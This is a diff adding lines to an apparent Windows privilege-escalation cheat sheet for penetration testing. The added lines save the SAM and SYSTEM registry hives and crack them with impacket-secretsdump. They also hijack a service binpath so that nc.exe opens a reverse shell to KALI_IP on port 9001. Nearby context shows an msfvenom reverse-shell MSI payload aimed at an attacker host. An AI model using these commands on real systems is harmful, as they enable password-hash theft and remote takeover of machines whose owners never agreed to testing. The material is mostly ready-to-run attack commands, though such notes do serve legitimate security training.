@@ -62,6 +62,14 @@ ipconfig /all && netstat -ano
 | SeLoadDriver | Load malicious kernel driver | Custom driver exploit |
 
 ```powershell
+C:\Users\Name\Desktop> reg save HKLM\SAM SAM
+C:\Users\Name\Desktop> reg save HKLM\SYSTEM SYSTEM
+
+# Then download to Kali and crack 
+$ impacket-secretsdump -sam SAM -system SYSTEM LOCAL
+```
+
+```powershell
 # Check privileges
 whoami /priv
 
@@ -90,6 +98,10 @@ Get-ModifiableService | Format-List *
 # Modify service binpath
 sc.exe config VulnService binpath= 'C:\Temp\shell.exe'
 sc.exe stop VulnService && sc.exe start VulnService
+
+# 
+upload nc.exe
+sc.exe config VSS binpath="C:\windows\system32\cmd.exe /c C:\Users\Name\Desktop\nc.exe -e cmd KALI_IP 9001"
 
 # AlwaysInstallElevated -> MSI payload
 # msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER LPORT=4444 -f msi -o privesc.msi
